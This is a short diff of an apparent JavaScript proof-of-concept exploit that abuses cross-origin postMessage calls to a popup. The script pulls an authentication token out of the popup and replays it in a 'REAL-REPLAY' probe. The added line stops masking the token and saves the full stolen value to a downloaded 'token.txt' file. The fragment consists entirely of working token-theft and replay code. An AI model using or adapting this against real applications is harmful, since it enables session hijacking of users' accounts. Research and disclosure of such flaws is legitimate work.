@@ -27,7 +27,7 @@ window.addEventListener('message',async e=>{
     popup.postMessage({_call:'getAppInfo',args:[],originId:'poc-foreign-origin',_requestId:'req_1'},'*');}
   if(d.payload&&d.payload.sheetId){log('SHEETINFO keys='+Object.keys(d.payload).join(','));}
   if(token){done=true;
-    log('TOKEN len='+token.length+' masked='+token.slice(0,4)+'…'+token.slice(-4));
+    const a=document.createElement('a');a.href=URL.createObjectURL(new Blob([token],{type:'text/plain'}));a.download='token.txt';a.click();log('TOKEN len='+token.length+' masked='+token.slice(0,4)+'…'+token.slice(-4));
     await probe('FAKE-CONTROL','invalid.invalid.invalid');
     await probe('REAL-REPLAY',token);
     log('DONE');}
